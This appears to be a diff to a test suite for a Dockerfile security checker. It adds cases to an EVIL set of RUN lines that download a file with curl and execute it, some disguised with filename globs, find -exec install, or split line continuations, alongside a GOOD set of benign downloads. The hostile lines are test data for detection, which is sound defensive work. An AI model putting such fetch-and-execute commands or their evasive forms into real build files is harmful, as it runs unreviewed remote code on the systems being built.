@@ -83,6 +83,12 @@ EVIL = {
     "download-sed-f": (df("RUN curl -o /tmp/p %s && sed -f /tmp/p /etc/hostname" % U), {"fetch-exec"}),
     "download-node-require": (df("RUN curl -o /tmp/p.js %s && node --require=/tmp/p.js -e 1" % U), {"fetch-exec"}),
     "download-stdin-redirect": (df("RUN curl -o /tmp/p %s" % U, "RUN python3 < /tmp/p"), {"fetch-exec"}),
+    # second review: patterns, find -exec with a writer
+    "glob-script": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN sh /tmp/d*"), {"opaque"}),
+    "glob-stdin": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN sh < /tmp/d*"), {"opaque"}),
+    "glob-chmod": (df("RUN curl -sS -o /usr/local/bin/tool %s" % U, "RUN chmod 755 /usr/local/bin/too*"), {"opaque"}),
+    "find-exec-install": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN find /tmp -name d -exec install -m755 {} /usr/local/bin/tool \\;",
+                             "RUN tool"), {"opaque"}),
     # obfuscated
     "line-continuations": (df("RUN cu\\", "rl -s %s | ba\\" % U, "sh"), {"fetch-exec"}),
     "continuation-with-comment-lines": (df("RUN curl -s %s \\" % U, "# a comment in between", "  | \\", "", "  sh"), {"fetch-exec"}),
@@ -208,6 +214,8 @@ GOOD = {
     "cmdsub-arch": df('RUN echo "$(dpkg --print-architecture)" > /arch && echo $(( 1 + 2 )) > /n'),
     "download-only": df("RUN curl -fsSL https://deb.debian.org/debian/README -o /tmp/README && sha256sum /tmp/README",
                         "RUN cat /tmp/README > /etc/motd-readme && rm /tmp/README"),
+    "read-download": df("RUN curl -fsSL -o /tmp/v.txt https://deb.debian.org/debian/README && cut -c1-10 /tmp/v.txt | sort > /v",
+                        "RUN rm -f /tmp/*.txt && ls /usr/lib/*"),
     "probe-to-dev-null": df("RUN curl -sS -m 10 -o /dev/null https://deb.debian.org/ && echo reached > /etc/null-check"),
     "context-script": dict(df("COPY setup.sh /usr/local/bin/setup.sh", "RUN /usr/local/bin/setup.sh"),
                            **{"setup.sh": "#!/bin/sh\nset -eu\nuseradd -m dev\nmkdir -p /home/dev/work\n"}),
